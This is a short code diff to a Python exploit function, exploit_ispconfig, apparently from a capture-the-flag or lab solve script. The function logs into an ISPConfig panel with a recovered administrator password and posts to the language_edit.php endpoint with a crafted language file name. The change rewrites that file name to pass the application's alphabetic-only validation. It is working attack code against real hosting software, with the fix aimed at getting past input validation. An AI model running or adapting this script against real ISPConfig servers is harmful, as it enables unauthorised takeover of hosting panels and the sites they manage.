@@ -215,7 +215,8 @@ def exploit_ispconfig(password: str) -> str:
     if "Username or Password wrong" in login.text:
         raise RuntimeError("ISPConfig rejected the recovered administrator credential")
 
-    lang_file = "nocturnal" + str(int(time.time())) + ".lng"
+    # ISPConfig validates language file names against an alphabetic-only pattern.
+    lang_file = "nocturnalci.lng"
     edit = session.post(
         base + "admin/language_edit.php",
         data={"lang": "en", "module": "help", "lang_file": lang_file},
